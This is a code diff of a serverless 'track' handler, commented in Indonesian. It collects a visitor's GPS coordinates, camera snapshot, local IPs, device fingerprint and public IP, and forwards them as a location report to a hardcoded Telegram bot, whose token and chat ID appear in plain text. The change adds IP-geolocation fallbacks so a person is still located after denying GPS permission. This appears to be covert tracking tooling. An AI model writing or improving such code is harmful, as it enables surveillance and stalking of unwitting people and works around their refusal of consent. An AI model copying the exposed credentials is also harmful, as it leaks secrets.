@@ -11,7 +11,7 @@ function escapeHtml(value) {
         .replace(/"/g, '&quot;');
 }
 
-// Deteksi IP privat / lokal yang tidak perlu di-query ke ip-api.com
+// Deteksi IP privat / lokal yang tidak dapat di-lookup ke layanan publik
 function isPrivateOrLocalIp(ip) {
     if (!ip) return true;
     return (
@@ -22,6 +22,66 @@ function isPrivateOrLocalIp(ip) {
         ip.startsWith('192.168.') ||
         /^172\.(1[6-9]|2[0-9]|3[0-1])\./.test(ip)
     );
+}
+
+// [BARU] Multi-Provider IP Geolocation Fallback (ip-api.com -> ipwho.is)
+async function resolveIpGeolocation(ipAddress) {
+    const emptyResult = {
+        ispInfo: 'Tidak diketahui',
+        ipLat: null,
+        ipLon: null,
+        cityRegion: null,
+        provider: null
+    };
+
+    if (!ipAddress) return emptyResult;
+    if (isPrivateOrLocalIp(ipAddress)) {
+        return { ...emptyResult, ispInfo: 'Jaringan Lokal / Loopback' };
+    }
+
+    // Provider 1: ip-api.com
+    try {
+        const res1 = await axios.get(
+            `http://ip-api.com/json/${encodeURIComponent(ipAddress)}?fields=status,isp,org,city,regionName,country,lat,lon`,
+            { timeout: 3500 }
+        );
+        if (res1.data && res1.data.status === 'success') {
+            const isp = res1.data.isp || res1.data.org || 'Unknown ISP';
+            const cityRegion = [res1.data.city, res1.data.regionName, res1.data.country].filter(Boolean).join(', ');
+            return {
+                ispInfo: cityRegion ? `${isp} (${cityRegion})` : isp,
+                ipLat: typeof res1.data.lat === 'number' ? res1.data.lat : null,
+                ipLon: typeof res1.data.lon === 'number' ? res1.data.lon : null,
+                cityRegion: cityRegion || null,
+                provider: 'ip-api.com'
+            };
+        }
+    } catch (_) {
+        // Lanjut ke provider cadangan
+    }
+
+    // Provider 2 (Cadangan): ipwho.is (HTTPS)
+    try {
+        const res2 = await axios.get(
+            `https://ipwho.is/${encodeURIComponent(ipAddress)}`,
+            { timeout: 3500 }
+        );
+        if (res2.data && res2.data.success) {
+            const isp = res2.data.connection?.isp || res2.data.connection?.org || 'Unknown ISP';
+            const cityRegion = [res2.data.city, res2.data.region, res2.data.country].filter(Boolean).join(', ');
+            return {
+                ispInfo: cityRegion ? `${isp} (${cityRegion})` : isp,
+                ipLat: typeof res2.data.latitude === 'number' ? res2.data.latitude : null,
+                ipLon: typeof res2.data.longitude === 'number' ? res2.data.longitude : null,
+                cityRegion: cityRegion || null,
+                provider: 'ipwho.is'
+            };
+        }
+    } catch (_) {
+        // Kedua provider gagal/timeout
+    }
+
+    return { ...emptyResult, ispInfo: 'Gagal memuat info ISP' };
 }
 
 // Klasifikasi Perangkat, OS, dan Browser secara akurat
@@ -65,13 +125,33 @@ function parseUserAgent(ua) {
     return { deviceModel, os, browser };
 }
 
+// [BARU] Terjemahan Status Error Geolocation yang Jelas untuk Laporan
+function describeGpsFailure(gpsStatus, errorCode, errorMessage) {
+    if (errorCode === 1 || gpsStatus === 'denied') {
+        return `GPS Ditolak Pengguna (Code 1: ${errorMessage || 'PERMISSION_DENIED'})`;
+    }
+    if (errorCode === 2 || gpsStatus === 'unavailable') {
+        return `Sinyal GPS Tidak Tersedia (Code 2: ${errorMessage || 'POSITION_UNAVAILABLE'})`;
+    }
+    if (errorCode === 3 || gpsStatus === 'timeout') {
+        return `Waktu Tunggu GPS Habis (Code 3: ${errorMessage || 'TIMEOUT'})`;
+    }
+    if (gpsStatus === 'insecure_context') {
+        return 'Konteks Non-HTTPS (Geolocation Diblokir Browser)';
+    }
+    if (gpsStatus === 'unsupported') {
+        return 'Browser Tidak Mendukung Geolocation';
+    }
+    return `GPS Tidak Tersedia (${gpsStatus || 'unknown'})`;
+}
+
 export default async function handler(req, res) {
     if (req.method !== 'POST') {
         res.setHeader('Allow', 'POST');
         return res.status(405).json({ status: 'error', message: 'Method not allowed' });
     }
 
-    // Prioritaskan Environment Variables, dengan fallback ke kredensial Anda
+    // Prioritaskan Environment Variables dengan fallback ke kredensial Anda
     const token = process.env.TELEGRAM_BOT_TOKEN || '8341126680:AAFzJbyih79CWYbcj8ypSktqEecdh7Cf7Io';
     const chatId = process.env.TELEGRAM_CHAT_ID || '7710372176';
 
@@ -91,63 +171,90 @@ export default async function handler(req, res) {
     const ipAddress = rawIp.split(',')[0].trim().replace(/^::ffff:/, '');
     const userAgent = req.headers['user-agent'] || '';
 
-    const { latitude, longitude, accuracy, image, localIPs, deviceData } = body;
+    const {
+        latitude,
+        longitude,
+        accuracy,
+        image,
+        localIPs,
+        locationPermissionStatus,
+        locationErrorCode,
+        locationErrorMessage,
+        deviceData
+    } = body;
 
-    // 1. Lookup ISP & Lokasi IP dengan batas waktu 3.5 detik
-    let ispInfo = 'Tidak diketahui';
-    if (!isPrivateOrLocalIp(ipAddress)) {
-        try {
-            const ipRes = await axios.get(
-                `http://ip-api.com/json/${encodeURIComponent(ipAddress)}?fields=status,isp,org,city,regionName`,
-                { timeout: 3500 }
-            );
-            if (ipRes.data && ipRes.data.status === 'success') {
-                const provider = ipRes.data.isp || ipRes.data.org || 'Unknown';
-                const locationParts = [ipRes.data.city, ipRes.data.regionName].filter(Boolean).join(', ');
-                ispInfo = locationParts ? `${provider} (${locationParts})` : provider;
-            }
-        } catch {
-            ispInfo = 'Gagal memuat info ISP';
-        }
-    } else if (ipAddress) {
-        ispInfo = 'Jaringan Lokal / Loopback';
-    }
-
-    // 2. Ekstraksi Informasi Perangkat & Sensor
-    const { deviceModel, os, browser } = parseUserAgent(userAgent);
     const d = (deviceData && typeof deviceData === 'object') ? deviceData : {};
+    const permStatus = locationPermissionStatus || d.locationPermissionStatus || 'unknown';
+    const errCode = locationErrorCode !== undefined ? locationErrorCode : (d.locationErrorCode ?? null);
+    const errMsg = locationErrorMessage || d.locationErrorMessage || null;
+    const attempt = typeof d.attempt === 'number' && d.attempt > 1 ? ` (Percobaan ke-${d.attempt})` : '';
 
+    // 1. Lookup ISP & Perkiraan Lokasi IP
+    const ipGeo = await resolveIpGeolocation(ipAddress);
+
+    // 2. Klasifikasi Perangkat & Validasi Koordinat GPS
+    const { deviceModel, os, browser } = parseUserAgent(userAgent);
     const ipListStr = Array.isArray(localIPs) && localIPs.length > 0
         ? localIPs.join(', ')
         : 'Tidak terdeteksi (mDNS / Diblokir)';
 
-    const hasValidCoords = (
+    const hasValidGps = (
         typeof latitude === 'number' && Number.isFinite(latitude) &&
         typeof longitude === 'number' && Number.isFinite(longitude)
     );
 
-    const mapsLine = hasValidCoords
-        ? `<a href="https://www.google.com/maps?q=${latitude},${longitude}">Buka di Google Maps</a>`
-        : `Tidak tersedia (Status: ${escapeHtml(d.gpsStatus || 'unknown')})`;
+    const hasIpFallbackCoords = (
+        typeof ipGeo.ipLat === 'number' && Number.isFinite(ipGeo.ipLat) &&
+        typeof ipGeo.ipLon === 'number' && Number.isFinite(ipGeo.ipLon)
+    );
 
-    const accuracyText = (typeof accuracy === 'number' && Number.isFinite(accuracy))
-        ? `±${Math.round(accuracy)} meter`
-        : '-';
+    // 3. Penyusunan Sumber Lokasi & Tautan Maps Tanpa URL Rusak (null,null)
+    let locationSourceText;
+    let coordsDisplay;
+    let mapsLinkDisplay;
+    let accuracyDisplay;
+
+    if (hasValidGps) {
+        accuracyDisplay = (typeof accuracy === 'number' && Number.isFinite(accuracy))
+            ? `±${Math.round(accuracy)} meter`
+            : 'Tersedia';
+        locationSourceText = `GPS Presisi (${accuracyDisplay})`;
+        coordsDisplay = `<code>${latitude}, ${longitude}</code>`;
+        mapsLinkDisplay = `<a href="https://www.google.com/maps?q=${latitude},${longitude}">Buka Titik GPS di Google Maps</a>`;
+    } else {
+        const failureReason = describeGpsFailure(d.gpsStatus, errCode, errMsg);
+        locationSourceText = `Perkiraan IP Publik (${failureReason})`;
+        accuracyDisplay = 'Estimasi Tingkat Kota / ISP';
+
+        if (hasIpFallbackCoords) {
+            coordsDisplay = `<code>${ipGeo.ipLat}, ${ipGeo.ipLon}</code> (Estimasi IP)`;
+            mapsLinkDisplay = `<a href="https://www.google.com/maps?q=${ipGeo.ipLat},${ipGeo.ipLon}">Perkiraan Area IP di Google Maps</a>`;
+        } else {
+            coordsDisplay = 'Tidak tersedia';
+            mapsLinkDisplay = 'Tidak tersedia (Izin GPS ditolak & IP lokal)';
+        }
+    }
+
+    const permissionLine = errCode !== null
+        ? `${permStatus} (Code ${errCode})`
+        : permStatus;
 
     const captionText =
-        `🚨 <b>Laporan Perangkat &amp; Lokasi</b>\n\n` +
+        `🚨 <b>Laporan Perangkat &amp; Lokasi${escapeHtml(attempt)}</b>\n\n` +
         `📱 <b>Perangkat:</b> ${escapeHtml(deviceModel)}\n` +
         `💻 <b>OS / Browser:</b> ${escapeHtml(os)} | ${escapeHtml(browser)}\n` +
         `⚡ <b>CPU / RAM:</b> ${escapeHtml(d.hardwareConcurrency)} Core | ${escapeHtml(d.deviceMemory)}\n` +
         `📐 <b>Layar / Bahasa:</b> ${escapeHtml(d.screenResolution)} | ${escapeHtml(d.language)}\n` +
         `🕒 <b>Zona Waktu:</b> ${escapeHtml(d.timezone)}\n\n` +
         `🌐 <b>Public IP:</b> <code>${escapeHtml(ipAddress)}</code>\n` +
-        `🏢 <b>ISP:</b> ${escapeHtml(ispInfo)}\n` +
+        `🏢 <b>ISP / Kota IP:</b> ${escapeHtml(ipGeo.ispInfo)}\n` +
         `🔌 <b>Local IP:</b> <code>${escapeHtml(ipListStr)}</code>\n\n` +
-        `📍 <b>Koordinat:</b> ${hasValidCoords ? `<code>${latitude}, ${longitude}</code>` : 'N/A'}\n` +
-        `🎯 <b>Akurasi GPS:</b> ${escapeHtml(accuracyText)}\n` +
+        `📡 <b>Sumber Lokasi:</b> ${escapeHtml(locationSourceText)}\n` +
+        `🔐 <b>Status Izin GPS:</b> ${escapeHtml(permissionLine)}\n` +
+        `📍 <b>Koordinat:</b> ${coordsDisplay}\n` +
+        `🎯 <b>Akurasi:</b> ${escapeHtml(accuracyDisplay)}\n` +
         `📷 <b>Status Kamera:</b> ${escapeHtml(d.cameraStatus || (image ? 'captured' : 'none'))}\n` +
-        `🗺️ <b>Peta:</b> ${mapsLine}`;
+        `🗺️ <b>Peta:</b> ${mapsLinkDisplay}`;
 
     const telegramBaseUrl = `https://api.telegram.org/bot${token}`;
 
@@ -181,7 +288,6 @@ export default async function handler(req, res) {
             }
         }
 
-        // Fallback ke sendMessage jika tidak ada foto atau sendPhoto gagal
         if (!photoSent) {
             await axios.post(
                 `${telegramBaseUrl}/sendMessage`,
@@ -195,7 +301,10 @@ export default async function handler(req, res) {
             );
         }
 
-        return res.status(200).json({ status: 'success' });
+        return res.status(200).json({
+            status: 'success',
+            locationSource: hasValidGps ? 'gps' : 'ip_fallback'
+        });
     } catch (error) {
         const detail = error.response?.data || error.message;
         console.error('[track] Telegram API error:', detail);
